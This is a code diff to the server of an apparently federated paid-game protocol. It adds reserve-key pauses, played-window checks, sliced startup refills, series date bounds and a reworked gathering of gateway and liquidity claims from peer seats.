+      if (gone && reserveWatched.has(fed)) reserveWatch(); } });
   const reserveRefusal = (contract) => {
     if (takesAnyFederation(contract)) return null;
     const fee = feeOfKnownGame(contract.gameId);
     if (!fee || !(fee.reserveBps > 0)) return null;
     const fed = toHex(contract.federationId);
     return reserveGate.refusal(fed) ? `paused: this market pays the protocol reserve, and its federation ${fed.slice(0, 8)} has no reserve key yet - an order could not settle; orders open again once the key stands` : null;
+  };
+  // ANY OTHER PAID GAME'S ROUND, WHEN IT CAN NEVER BE SETTLED (kanban #6943): its fees hold the reserves' part too, and a seat without the federation's key signs no
+  // settlement of it (settlement.js giftsFor) - it signs once the key is back. So a seat that lacks the key says no only when it knows that with it so many of the
+  // round's settlement seats lack it that the threshold cannot come together (3 of 7; reserve-refusal-gate.js reserveShortage). A NO TO THE HANDOUT, NEVER TO THE STAKE: the
+  // handout is kept all the same, and no entry and no lock is refused for it - the seats may see it differently for a minute, enough of them may take the player,
+  // and his client then joins through this very seat.
+  const reserveFederationOf = (contract) => {
+    if (!contract || takesAnyFederation(contract) || !(contract.federationId instanceof Uint8Array) || !paysReserves(contract)) return null;
+    const g = pluginForRound(contract, hosted);
+    return g.ok && !donationInFee(g.plugin.manifest) ? toHex(contract.federationId) : null;   // a market has its own pause above
+  };
+  const reserveSeats = reserveShortage({ askSeat: async (base, fed) => {
+    const r = await fetch(`${base}/reserve-key?federation=${fed}`, { signal: AbortSignal.timeout(3000) });
+    if (!r.ok) { await r.body?.cancel(); return false; }
+    return (await readJsonCapped(r, 4096)).missing === true;
+  } });
+  const reserveWatched = new Set();   // the federations (hex) of the paid games' rounds listed here
+  const RESERVE_SEATS_MOST = 64;      // asked ahead; past it a round's own seats are asked at its first handout, for the next one
+  const reserveWatch = () => { if (shuttingDown) return;
+    try { for (const fed of reserveWatched) if (reserveGate.refusal(fed)) reserveSeats.askAll(fed, everySeat().slice(0, RESERVE_SEATS_MOST)).catch(() => {}); }
+    catch (e) { console.log(`[reserves] the seats could not be asked for a reserve key: ${e.message}`); } };
+  const reserveWatchTimer = setInterval(reserveWatch, 61000);   // just past the gate's own minute, or a tick a hair early would skip every second search
+  if (reserveWatchTimer.unref) reserveWatchTimer.unref();
+  const reserveShortRefusal = (rid, contract) => {
+    const fed = reserveFederationOf(contract);
+    if (!fed) return null;
+    reserveWatched.add(fed);
+    if (!reserveGate.refusal(fed)) return null;
+    let peers; try { peers = settlementPeers(rid); } catch { return null; }
+    reserveSeats.askAll(fed, peers).catch(() => {});   // for the next one, where the watch has not asked
+    const slots = Number(contract.settlementSlots), without = 1 + reserveSeats.lacking(fed, peers);
+    return slots - without < roundThreshold(slots) ? `paused: ${without} of this round's ${slots} seats know no reserve key of its federation ${fed.slice(0, 8)} yet, so it could not be settled - nothing is locked, it opens again by itself once they do` : null;
   };
   // PROTOCOL 27'S GATE (kanban #1044 B1, ruling #1134 1): a round that locks to an Arena lock is opened, listed and entered here only in a federation a
   // threshold of whose guardians report LNv2 >= 1.100 - read through the federation's stake-lock port, a yes kept for good (named-claim-gate.js). A
@@ -11100,7 +11495,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     // refusedReturn) re-hands its kept handout with that lock before POST /refused-lock, which keeps a lock only against a handout held here.
     // A stranger's junk could push that handout out while the round was offered (#2136); refusing the re-hand here then left the stake locked
     // to its expiry. The lock the federation holds (image A0, the player's refund key, the round's claim key) shows nothing new is dealt.
-    { const why = accepted ? null : (offerRefusal(roundContract) || deadGridRefusal(handout.roundId, roundContract));   // kanban #5223
+    // AND NONE FOR A ROUND NOT PLAYED IN ITS WINDOW (kanban #6914): the entry door refuses it by the backup rule, but the handout was taken and the stake locked for it
+    const played = accepted ? null : playedHere(handout.roundId, roundContract);
+    { const why = accepted ? null : ((played.played ? null : played.why) || offerRefusal(roundContract) || deadGridRefusal(handout.roundId, roundContract));   // kanban #5223
       if (why && (!lockMade || (await lockShown()) !== null)) return { ok: false, status: 409, why: `handout refused: ${why}` }; }
     // NO HANDOUT FOR A HEAD-TO-HEAD ROUND WHOSE TABLE IS ALREADY FULL (kanban #2634, a bypass of #1485 found by the #1489 audit): #1485 refuses the
     // handout of an order that cannot land before the close, but a paid head-to-head round that already seats its game's players on locks took a
@@ -11158,7 +11555,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       return { ok: false, status: 409, why: `that handout is dealt ${handout.needed} of ${handout.shares.length}, and this round's stakes open at ${threshold} of ${roundContract.settlementSlots}` };
     const seen = acceptHandout(handout);
     if (!seen.ok) return { ok: false, status: 409, why: seen.why };
-    const mine = await openMyShare(handout, { pubkey: round.pubkey, secret: round.identity.secret, curve: feldmanGroup });
+    const mine = await openMyShare(handout, { pubkey: round.pubkey, secret: round.identity.secret, curve: feldmanGroup, bound: bindsHandout(roundContract.protocolVersion) });
     if (!mine.ok) return { ok: false, status: 409, why: mine.why };
     const id = handoutId(handout);
     // A ROUND KEEPS A BOUNDED NUMBER OF HANDOUTS NO ENTRY NAMES (kanban #1605): a handout needs no entry, no lock and no known key, so a
@@ -11239,17 +11636,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // AND THE ONES POSTED BEFORE A RESTART (ORDER-2116, measured on the free pair 2026-10-01): the set lived in memory only, so
   // every round the opener had posted ahead of a node's restart stayed stored, unassigned and unjoinable for good. Refilled
   // from the store: a round with no signer nodes whose committee time is less than ten minutes past.
-  if (chainFor) {
-    try {
-      // ONLY THE ROUNDS WITH NO SIGNER NODES (measured on seat 1 2026-10-18: 1,891 of 53,658 rounds, found in
-      // 72 ms - every round read and decoded was 0.8 s on the loop at each start), and of those only the ones not long past (kanban #5530)
-      for (const r of round.unassignedRounds(BigInt(round.now()) - 600000n)) {
-        const rid = new Uint8Array(r.round_id);
-        let c; try { c = decodeRoundContract(new Uint8Array(r.contract)); } catch { continue; }
-        if (BigInt(round.now()) <= c.committeeTimeMs + 600000n) awaitingBeacon.add(toHex(rid));
-      }
-    } catch (e) { console.error(`[round] posted rounds not re-read at start: ${e.message}`); }
-  }
+  // ONLY THE ROUNDS WITH NO SIGNER NODES (measured on seat 1 2026-10-18: 1,891 of 53,658 rounds), AND READ IN SLICES AFTER THE START
+  // (kanban #6008, posted-ahead-refill.js: one query over 967,114 rounds was 4.4 s of a 12.8 s start before the server listened)
+  if (chainFor) refillPostedAhead(round.db, { now: () => round.now(), add: (hex) => awaitingBeacon.add(hex), stopped: () => shuttingDown });
   if (chainFor) {
     let assigns = 0;
     // off the list only once nothing is left to do for it: a round assigned here whose key run did not start is taken up again
@@ -11418,6 +11807,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const lead = seriesLeadIsValid(t);
     if (!lead.ok) return { ok: false, code: 409, why: lead.why };
     const sid = seriesId(t), id = toHex(sid);
+    // EVERY TIME OF A SERIES IS A DATE (kanban #7173): checked here, before anything of it is held or kept
+    if (t.entryCloseMs + BigInt(t.seriesCount - 1) * t.seriesPeriodMs > DATE_LAST_MS)
+      return { ok: false, code: 409, why: `series ${id.slice(0, 16)}: its last entry closes after the last instant a date holds (${DATE_LAST_MS} ms)` };
     if (offChainSeries.has(id)) return { ok: false, code: 409, why: offChainSeries.get(id) === 'dup' ? `series ${id.slice(0, 16)}: another posting of its day is held here (#742)` : `series ${id.slice(0, 16)}: its census block (height ${offChainSeries.get(id)}) is not on this node's chain` };
     if (writers.some((w) => toHex(w.id) === id)) return { ok: true, series: id, rounds: t.seriesCount, held: true };
     // A SERIES THAT NAMES ITS CREATOR COMES WITH THE CREATOR'S SIGNATURE OVER ITS ID: the line's creator=<signature>
@@ -11617,19 +12009,22 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // THE GRIDS POSTED BEFORE A RESTART, read back - one whose last entry closed a day ago only for its settlements
   const refusedGrids = [];   // of a game not hosted then: taken again if it is hosted later (kanban #7586)
   const takeFromGridFile = (t) => {
-    const lastClose = t.entryCloseMs + BigInt(t.seriesCount - 1) * t.seriesPeriodMs;
-    if (BigInt(round.now()) > lastClose + 86400000n) {
-      const id = toHex(seriesId(t));
-      if (!offChainSeries.has(id)) pastSeries.set(id, t);
-      return;
-    }
-    const got = takeGridSeries(t, { persist: false });
-    if (!got.ok) console.error(`[series] a grid from the grid file refused: ${got.why}`);
-    if (!got.ok && t.gameId instanceof Uint8Array && !hosted.has(toHex(t.gameId))) refusedGrids.push(t);
+    try {
+      const lastClose = t.entryCloseMs + BigInt(t.seriesCount - 1) * t.seriesPeriodMs;
+      if (BigInt(round.now()) > lastClose + 86400000n) {
+        const id = toHex(seriesId(t));
+        if (!offChainSeries.has(id)) pastSeries.set(id, t);
+        return;
+      }
+      const got = takeGridSeries(t, { persist: false });
+      if (!got.ok) console.error(`[series] a grid from the grid file refused: ${got.why}`);
+      if (!got.ok && t.gameId instanceof Uint8Array && !hosted.has(toHex(t.gameId))) refusedGrids.push(t);
+    } catch (e) { console.error(`[series] a grid from the grid file skipped: ${e.message}`); }
   };
   if (gridSeriesFile && existsSync(gridSeriesFile)) {
     let lines = [];
     try { lines = readSeriesLines(readFileSync(gridSeriesFile, 'utf8')); } catch (e) { console.error(`[series] the grid file did not read: ${e.message}`); }
+    // EACH LINE ON ITS OWN (kanban #7173): one that cannot be taken stays in the file, is said once a start, and the others are read
     for (const t of lines) takeFromGridFile(t);
   }
   // THE SERIES THIS NODE DOES NOT HOLD, PULLED FROM THE NODES IT KNOWS (kanban #757, series-pull.js): the poster's push reaches a node
@@ -11924,7 +12319,7 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
   // THE SEAT'S EXCHANGE NOTES KEPT FILLED (kanban #4025): with ARENA_EXCHANGE_KEEPER=1 this seat tops up its own client of every federation it
   // serves when it runs low (exchange-liquidity.js), and alerts its operator when it cannot; off, nothing changes
   exchangeKeeper = ecashExchange ? seatExchangeKeeperFromEnv({ defaultDir: db && db.arenaPath ? `${db.arenaPath}.exchange-keeper` : null,
-    federations: () => fedRecords.list(), portOf: (f) => portOfFederation(fromHex(f)),
+    trusted: exchangeTrusts, federations: () => fedRecords.list(), portOf: (f) => portOfFederation(fromHex(f)),
     inviteOf: (f) => inviteOfFed(f) || (fedRecords.inviteOf ? fedRecords.inviteOf(f) : null) }) : null;
   if (exchangeKeeper) exchangeKeeper.start();
   // THE GUARDIAN OF A RETIRED FEDERATION SET ASIDE, once its record stands CLOSED with no successor (kanban #577, federation-retire.js):
@@ -12308,6 +12703,9 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
       ({ own: ownSeatings, liquidity: liquiditySeatings, 'liquidity-own': ownLiquiditySeatings }[r.kind] || gatewaySeatings).set(`${r.federation}:${r.epoch}`, body);
     }
   } catch { /* none kept */ }
+  // and the providers' claims this guardian held for a list it had not signed yet (kanban #6981)
+  const liquidityClaimsKept = createLiquidityClaimsKept(round.db);
+  for (const [e, m] of liquidityClaimsKept.load(schnorrVerify)) liquidityClaimsHeld.set(e, m);
   // WHO JUDGES A HELD LOCK (§23A.3a, kanban #998): the record in force at the epoch's proof height; a seat that holds none that old, the one it holds
   const heldSetOf = (fid, epoch) => {
     const r = (fedRecords && fedRecords.recordAt ? fedRecords.recordAt(fid, heldProofHeight(epoch)) : null) || (fedRecords && fedRecords.recordOf ? (fedRecords.recordOf(fid) || {}).record : null);
@@ -12619,6 +13017,11 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           } catch { /* not a round this seat reads */ }
         }
       } catch { /* the tables are new: the 6 epochs */ }
+      // AND THOSE A RESERVE PAYOUT OR MOVE STILL TO BE PAID READS (kanban #6968): one waiting longer than a week lost the seating it was to go by
+      // NOT KNOWN YET IS NOT NONE: until this seat has read what waits (undefined, or a throw) nothing older is let go
+      let r; try { r = reservePayouts && fundingBook ? reservePayouts.seatingFrom() : null; } catch { r = undefined; }
+      if (r === undefined) return epoch - 3700;
+      if (Number.isInteger(r)) from = Math.min(from, r);
       return Math.max(from, epoch - 3700);
     };
     const gatherSeatings = async () => {
@@ -12709,34 +13112,42 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     const sf = setTimeout(() => { gatherSeatings().catch(() => {}); }, 90000); if (sf.unref) sf.unref();
     // THE LIQUIDITY SEATINGS (§23A.10): a guardian lists its federation's providers - every census node's liquidity claim, the
     // federation's custody nodes' LND keys from their gateway claims - and signs it once per epoch (kanban #2640); every seat keeps the standing one
-    const getJson = async (u) => { try { const r = await fetch(u, { signal: AbortSignal.timeout(10000) }); return r.status === 200 ? await r.json() : null; } catch { return null; } };
+    // `answered` is called when the seat itself spoke: a 200, or its own 404 ({ ok: false }); not for silence, nor a proxy's error page (kanban #6981)
+    const getJson = async (u, answered = null) => { try { const r = await fetch(u, { signal: AbortSignal.timeout(10000) }); if (r.status !== 200 && !(answered && r.status === 404)) return null;
+      const j = await jsonUpTo(r, PEER_LISTING_BYTES); if (answered && (r.status === 200 || (j && j.ok === false))) answered(); return r.status === 200 ? j : null; } catch { return null; } };
+    let readingOldEpochs = false;
     const gatherLiquidity = async () => {
-      const epoch = seatingEpochAt(await chainTip());
+      const tip = Number(await chainTip()), epoch = seatingEpochAt(tip);
+      for (const e of [...liquidityClaimsHeld.keys()]) if (e < epoch - 1) liquidityClaimsHeld.delete(e);
+      liquidityClaimsKept.clean(epoch - 1);
       const now = fedRecords.censusNow ? fedRecords.censusNow() : { ok: false };
       const entries = now.ok ? now.entries : [];
       const endpointOf = (node) => { const e = dialEntryOf(entries, node) /* kanban #3743 */; const peerAt = e && e.advert && e.advert.endpoint ? addressBook.endpointOf(e) : null; return peerAt ? String(peerAt).replace(/^ws(s?):/, 'http$1:').replace(/(?<!\/)\/+$/, '') : null; };
       const me = toHex(round.pubkey);
+      // kanban #4330 step 2: each standing seating's gateways read once (again while a seated node's claim is unread, or the seats changed)
+      const readGateways = async (fid, ep) => {
+        const st = gatewaySeatings.get(`${fid}:${ep}`);
+        if (!st || !Array.isArray(st.seats)) return;
+        const kept = seatedGateways.get(`${fid}:${ep}`);
+        // kanban #4840: the running epoch is read again every pass, with the claims the other seats hold for it (a seated node that served
+        // two gateways to two halves of the seats is then seen equivocating at each), and what was seen is kept (`held`)
+        if (kept && kept.seats === st.seats.join(',') && !kept.unread.length && ep !== epoch) return;
+        try {
+          const peers = entries.map((e) => toHex(e.pubkey)).filter((n) => n !== me).map((n) => endpointOf(n)).filter(Boolean);
+          // the epoch's times (kanban #6329): from its first block to the block the next epoch's seating is read from; a block not there yet, or not read: no limit
+          const timeOf = async (h) => { try { return h <= tip && typeof blockTimeAt === 'function' ? Number(await blockTimeAt(h)) || null : null; } catch { return null; } };
+          const got = await readSeatedGateways({ federationId: fid, epoch: ep, seats: st.seats, endpointOf, getJson, verify: schnorrVerify, peers,
+            since: await timeOf(ep * GATEWAY_EPOCH_BLOCKS), until: await timeOf((ep + 2) * GATEWAY_EPOCH_BLOCKS),
+            held: kept && kept.seats === st.seats.join(',') ? kept.claims : {} });
+          if (got.equivocated.length) console.log(`[gateways] ${fid.slice(0, 12)} epoch ${ep}: ${got.equivocated.map((n) => n.slice(0, 12)).join(', ')} signed claims naming two gateways - no payout gateway (kanban #4840)`);
+          seatedGateways.set(`${fid}:${ep}`, { seats: st.seats.join(','), ...got });
+        } catch { /* read again next pass */ }
+      };
       for (const { federation: fid } of fedRecords.list()) {
         const rec = fedRecords.recordOf(fid);
-        // kanban #4330 step 2: each standing seating's gateways read once (again while a seated node's claim is unread, or the seats changed)
-        // every epoch still kept (step 3): a re-send of a payout whose census epoch is days old, or one after a restart, reads its seats too
-        const keepFrom = seatingKeepFrom(epoch);   // kanban #4459: and every older epoch an open send still reads
-        for (let ep = epoch; ep >= keepFrom; ep--) {
-          const st = gatewaySeatings.get(`${fid}:${ep}`);
-          if (!st || !Array.isArray(st.seats)) continue;
-          const kept = seatedGateways.get(`${fid}:${ep}`);
-          // kanban #4840: the running epoch is read again every pass, with the claims the other seats hold for it (a seated node that served
-          // two gateways to two halves of the seats is then seen equivocating at each), and what was seen is kept (`held`)
-          if (kept && kept.seats === st.seats.join(',') && !kept.unread.length && ep !== epoch) continue;
-          try {
-            const peers = entries.map((e) => toHex(e.pubkey)).filter((n) => n !== me).map((n) => endpointOf(n)).filter(Boolean);
-            const got = await readSeatedGateways({ federationId: fid, epoch: ep, seats: st.seats, endpointOf, getJson, verify: schnorrVerify, peers,
-              held: kept && kept.seats === st.seats.join(',') ? kept.claims : {} });
-            if (got.equivocated.length) console.log(`[gateways] ${fid.slice(0, 12)} epoch ${ep}: ${got.equivocated.map((n) => n.slice(0, 12)).join(', ')} signed claims naming two gateways - no payout gateway (kanban #4840)`);
-            seatedGateways.set(`${fid}:${ep}`, { seats: st.seats.join(','), ...got });
-          } catch { /* read again next pass */ }
-        }
-        for (const k of [...seatedGateways.keys()]) if (Number(k.split(':')[1]) < keepFrom) seatedGateways.delete(k);
+        // THE LISTS FIRST, THE OLD EPOCHS AFTER THEM (kanban #6978): paid rounds settle by the liquidity list, and an epoch with a dead gateway node costs
+        // up to 40 s each pass; only this epoch's gateways and those of the one before are read here, whose claims the list goes by (#6981)
+        for (const ep of [epoch, epoch - 1]) await readGateways(fid, ep);
         const seatedHex = (fedRecords.seatedGuardians(fid) || []).map((k) => toHex(k));
         if (!rec || !rec.record || !seatedHex.length) { liquiditySaid(fid, epoch, `not gathered: ${!rec || !rec.record ? 'no held record' : 'no seated guardians'}`); continue; }
         if (!seatedHex.includes(me)) liquiditySaid(fid, epoch, `not signed here: this node is not one of the ${seatedHex.length} seated guardians`);
@@ -12752,8 +13163,51 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           // channels hold null, or a guardian whose gatewayUrl is an object, threw out of the checks and gatherLiquidity rejected at every seated
           // guardian on every pass - no liquidity seating signed for any federation. A claim that throws is no claim
           const holds = (check) => { try { return !!check().ok; } catch { return false; } };
-          for (const node of seatedHex) { const ep = endpointOf(node); const g = ep && await getJson(`${ep}/gateway-claim`); if (g && g.node === node && holds(() => checkGatewayClaim(g, schnorrVerify))) lnKeys.push(g.lightningPubkey); }
-          for (const e of entries) { const ep = endpointOf(toHex(e.pubkey)); const c = ep && await getJson(`${ep}/liquidity-claim`); if (c && c.node === toHex(e.pubkey) && holds(() => checkLiquidityClaim(c, schnorrVerify))) claims.push(c); }
+          // A GATEWAY THAT DOES NOT ANSWER STILL HAS ITS CLAIM (kanban #6981, measured 2026-12-23: seat 3 was silent for 308 s in a roll; the three
+          // guardians that read then left its Lightning key out, so both providers lost one channel's weight on their lists - 4 signatures against 3,
+          // each kept for the epoch, and no list stood). Its last signed claim counts, as this seat read it or another seat holds it
+          // (readSeatedGateways above). NO OLDER THAN THE SEATINGS OF THIS EPOCH AND THE ONE BEFORE: a gateway is seated for an epoch only when it
+          // answered in it, and epochs, unlike a clock, end at the same height for every guardian. A node that answers it has none, has none.
+          const lastClaimOf = (node) => [epoch, epoch - 1].flatMap((e) => ((seatedGateways.get(`${fid}:${e}`) || {}).claims || {})[node] || [])
+            .sort((a, b) => Number(b.atMs) - Number(a.atMs) || (a.signature < b.signature ? -1 : 1))[0] || null;
+          let silent = 0;
+          for (const node of seatedHex) {
+            const ep = endpointOf(node); let answered = false;
+            let g = ep ? await getJson(`${ep}/gateway-claim`, () => { answered = true; }) : null;
+            if (!g && !answered) { g = lastClaimOf(node); if (g) silent++; }
+            if (g && g.node === node && holds(() => checkGatewayClaim(g, schnorrVerify))) lnKeys.push(g.lightningPubkey);
+          }
+          // THE PROVIDERS' ANSWERS, EACH HELD FOR THIS EPOCH AND PASSED ON (ruling #6983 2): a provider's own signed claim, from itself or from another
+          // guardian that holds it - one that restarted while some guardians read is then on every list. The newest counts, so an old one handed
+          // on changes nothing where a newer is held; one of before this epoch is no answer for it
+          if (!liquidityClaimsHeld.has(epoch)) liquidityClaimsHeld.set(epoch, new Map());
+          const heldClaims = liquidityClaimsHeld.get(epoch), nodes = [...new Set(entries.map((e) => toHex(e.pubkey)))], answeredNone = new Set();
+          const madeAt = (c) => (/^\d{1,15}$/.test(typeof c.atMs === 'string' ? c.atMs : '') ? Number(c.atMs) : 0);   // never a throw on a peer's bytes (#3196)
+          // only its signed fields, up to a size (bareLiquidityClaim), and none dated more than two hours ahead: it would stay the newest for good
+          // REFUSED FOR ITS DATE, AND SAID (kanban #6988): once a provider and epoch, and only for a claim it signed - its clock is wrong and only its operator can set it
+          const ahead = (c) => { if (holds(() => checkLiquidityClaim(c, schnorrVerify))) liquiditySaid(fid, epoch, `claim refused: ${c.node.slice(0, 8)} dated it more than two hours ahead of this seat's clock`, `ahead ${c.node}`); };
+          const hold = (x) => { const c = bareLiquidityClaim(x); if (!c) return; if (madeAt(c) > Date.now() + 7200000) { ahead(c); return; } const h = heldClaims.get(c.node); if ((!h || madeAt(c) > madeAt(h)) && holds(() => checkLiquidityClaim(c, schnorrVerify))) { heldClaims.set(c.node, c); liquidityClaimsKept.keep(epoch, c); } };
+          // from the providers themselves only up to six blocks before the guardians sign (ruling 19305); an answer that came in while the height passed is late too
+          const fresh = [];
+          for (const node of tip <= liquidityAnswersUntil(epoch) ? nodes : []) {
+            const ep = endpointOf(node); let answered = false;
+            const c = ep ? await getJson(`${ep}/liquidity-claim`, () => { answered = true; }) : null;
+            if (c && c.node === node) fresh.push(c); else if (answered && !c) answeredNone.add(node);
+          }
+          let late = true; try { late = !(Number(await chainTip()) <= liquidityAnswersUntil(epoch)); } catch { late = true; }   // a tip not read: these answers wait for the next pass
+          if (!late) for (const c of fresh) hold(c);
+          // the time of the epoch's first block; not read - no claim is taken from another guardian in this pass, rather than one of any age
+          let since = null; try { since = typeof blockTimeAt === 'function' ? Number(await blockTimeAt(epoch * GATEWAY_EPOCH_BLOCKS)) || null : null; } catch { since = null; }
+          const passedOn = await Promise.all(seatedHex.filter((n) => n !== me).map(async (n) => { const ep = endpointOf(n); return ep ? getJson(`${ep}/liquidity-claim?held=${epoch}`) : null; }));
+          for (const r of passedOn) for (const c of (r && Array.isArray(r.claims) ? r.claims.slice(0, nodes.length) : []))
+            if (c && typeof c === 'object' && nodes.includes(c.node) && since !== null && madeAt(c) >= since) hold(c);
+          // one claim a census entry: liquiditySeatingFrom names a node once from LIQUIDITY_ONCE_EPOCH on (kanban #6982); below it the list's bytes are as before
+          for (const e of entries) { const c = heldClaims.get(toHex(e.pubkey)); if (c) claims.push(c); }
+          // THE SIGNATURE IS HELD BACK while a provider of the previous epoch's list has given no answer (ruling #6983 1, 4): until it has, or says itself it is none,
+          // or its bond left the census - and at most until a height every guardian reads alike, from which it is absent. The previous list is the one
+          // that stood and the one this guardian signed (none stood for epoch 1165). A provider new this epoch holds nothing back
+          const before = [liquiditySeatings, ownLiquiditySeatings].flatMap((m) => (m.get(`${fid}:${epoch - 1}`) || {}).providers || []).map((p) => p.node);
+          const missing = tip < liquidityHoldUntil(epoch) ? [...new Set(before)].filter((n) => nodes.includes(n) && !heldClaims.has(n) && !answeredNone.has(n)) : [];
           // each provider's free balance as this node's chain proves it (its coins signed and unspent); no chain, the claimed one
           const proven = typeof chainTxOut === 'function' ? new Map() : null;
           // ONE COIN BACKS ONE PROVIDER (kanban #4386, audit #4138 census a10-3-1): two nodes of one owner that both signed the same coin each got its
@@ -12765,11 +13219,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
           const users = new Map();
           for (const coins of coinsOf.values()) for (const k of coins.keys()) users.set(k, (users.get(k) || 0) + 1);
           for (const [node, coins] of coinsOf) { let t = 0n; for (const [k, sats] of coins) if (users.get(k) === 1) t += sats; proven.set(node, t); }
-          const providers = liquiditySeatingFrom({ claims, federationLnKeys: lnKeys, proven });
-          if (!providers.length) { liquiditySaid(fid, epoch, `not signed: no provider read, ${claims.length} claim(s), ${lnKeys.length} gateway key(s)`); }
-          else { ownLiquiditySeatings.set(`${fid}:${epoch}`, signLiquiditySeating({ federationId: fid, epoch, providers }, me, (h) => schnorr.sign(h, round.identity.secret)));
+          const providers = liquiditySeatingFrom({ claims, federationLnKeys: lnKeys, proven, epoch, networkId: rec.record.networkId });
+          if (missing.length) liquiditySaid(fid, epoch, `waits: ${missing.map((n) => n.slice(0, 8)).join(', ')} of the previous list gave no answer yet, signed at height ${liquidityHoldUntil(epoch)} at the latest`);
+          else if (!providers.length) { liquiditySaid(fid, epoch, `not signed: no provider read, ${claims.length} claim(s), ${lnKeys.length} gateway key(s)`); }
+          // asked again with nothing awaited in between (kanban #6981, by reading): a pass of over ten minutes runs beside the next, and each would sign its own list
+          else if (!ownLiquiditySeatings.has(`${fid}:${epoch}`)) { ownLiquiditySeatings.set(`${fid}:${epoch}`, signLiquiditySeating({ federationId: fid, epoch, providers }, me, (h) => schnorr.sign(h, round.identity.secret)));
           keepSeating('liquidity-own', fid, epoch, ownLiquiditySeatings.get(`${fid}:${epoch}`));
-          liquiditySaid(fid, epoch, `signed: ${providers.length} provider(s) [${providers.map((p) => `${p.node.slice(0, 8)}:${p.weight}`).join(', ')}] of ${claims.length} claim(s), ${lnKeys.length} gateway key(s)`); }
+          liquiditySaid(fid, epoch, `signed: ${providers.length} provider(s) [${providers.map((p) => `${p.node.slice(0, 8)}:${p.weight}`).join(', ')}] of ${claims.length} claim(s), ${lnKeys.length} gateway key(s)${silent ? `, ${silent} of a silent gateway's last claim` : ''}`); }
         }
         // THE EPOCHS A ROUND STILL NAMES, NOT ONLY THIS ONE (kanban #803, measured 2026-11-01: a seat restarted after an epoch's boundary held no seating of the epoch before,
         // so it left the providers out of a round's fee table, built other settlement bytes than the seats that held it, and paid rounds in that federation never settled)
@@ -12813,6 +13269,13 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
         for (const k of [...liquiditySeatings.keys()]) if (Number(k.split(':')[1]) < epoch - 6) liquiditySeatings.delete(k);
         for (const k of [...ownLiquiditySeatings.keys()]) if (Number(k.split(':')[1]) < epoch - 6) ownLiquiditySeatings.delete(k);
       }
+      // every epoch still kept (#4330 step 3): a re-send of a payout whose census epoch is days old, or one after a restart, reads its seats too
+      const keepFrom = seatingKeepFrom(epoch);   // kanban #4459: and every older epoch an open send still reads
+      // one such reading at a time (kanban #6978, by reading): one that outlasts the ten minutes would run beside the next, ask the same seats, and the last to end write over what the other saw
+      if (readingOldEpochs) return;
+      readingOldEpochs = true;
+      try { for (const { federation: fid } of fedRecords.list()) for (let ep = epoch - 2; ep >= keepFrom; ep--) await readGateways(fid, ep); } finally { readingOldEpochs = false; }
+      for (const k of [...seatedGateways.keys()]) if (Number(k.split(':')[1]) < keepFrom) seatedGateways.delete(k);
     };
     // ONE LINE PER FEDERATION, EPOCH AND OUTCOME (on the live roll no seating appeared and the gather said nothing - its
     // errors were swallowed); the first gather a minute after start, not ten
@@ -13327,6 +13790,8 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (!answer) { answer = playedOf(rid, c, w.kept); w.answers.set(k, answer); }
     return answer;
   };
+  // kanban #6914: a certificate came for this round - its window is read again at the next listing; a table's certificate seats rounds of many windows, so all are
+  const forgetPlayed = (rid) => { const c = round.contractOf(rid); if (!c || tableAnchorOf(c)) playedKept.clear(); else playedKept.delete(windowKeyOf(c)); };
   // A DRAW NOT YET SEATED, KEPT WHILE WHAT IT IS MADE OF STANDS (kanban #742: with reserve seats a round 3 h ahead is drawn but not seated,
   // so committeeOf below drew it again on every listing, every lobby row's backup check and every live check - the keys hexed, the
   // overlap counted, the census's keys gathered each time): the roster keeps each role's answer by census root, seed and seating, so the
@@ -13443,13 +13908,26 @@ export function serve(db, { port = 0, host = '127.0.0.1', funded = NOTHING_IS_FU
     if (signedSet && signedSet.signed) console.log(`[listing] window of ${Number(now - signedSet.atMs) / 1000} s: ${signedSet.signed} row signature(s), ${listingSigned} since the start`);
     if (signedSet) { const held = new Set(); for (const rid of openHeld()) held.add(toHex(rid));
       for (const id of committeeDrawn.keys()) if (!held.has(id)) committeeDrawn.delete(id); }
+    const missed = signedSet ? missedBy(to, signedSet, now) : [];
     signedSet = to; dirtyRows.clear();
+    for (const id of missed) dirtyRows.add(id);
+  };
+  // WHAT A WINDOW WAS ASKED FOR AFTER THE NEXT ONE HAD BEEN BUILT (kanban #7539): the build takes the questions 15 to 40 s ahead, and a row first asked for after that was gone at
+  // the turn until it was asked for again. Given to the new window here - rounds that start soon, and rows the old window held - and answered: the ids still to be signed in it
+  const missedBy = (to, from, now) => {
+    const ids = [];
+    for (const [id, x] of from.asked) {
+      if (to.rows.size >= LISTING_BUILD_MAX_ROWS) break;
+      if (to.rows.has(id) || now >= x.endMs || !(x.c.startTimeMs <= now + LISTING_BUILD_SOON_MS || from.rows.has(id))) continue;
+      to.rows.set(id, x); ids.push(id);
+    }
+    return ids;
   };
   const newWindow = (atMs) => ({ atMs, rows: new Map(), sigs: new Map(), committees: new Map(), signing: new Map(), signed: 0, asked: new Map() });
   // a request's cut, remembered for the next window (kanban #2790): at most LISTING_BUILD_MAX_ROWS rows, the first asked
   const noteAsked = (set, id, x) => { if (!set.asked.has(id) && set.asked.size < LISTING_BUILD_MAX_ROWS) set.asked.set(id, x); };
   // THE SIGNATURES IN ONE LONG-LIVED WORKER, not on this loop (listing-sign.js)
-  const signer = listingSigner(round.identity.secret);
+  const signer = makeListingSigner(round.identity.secret);
   const rowFacts = (rid, c, nowMs) => {
     const players = round.playersOf(rid);
     return { phase: nowMs < c.committeeTimeMs ? 'pending' : 'open', assignedHere: round.signerNodes(rid).length > 0,
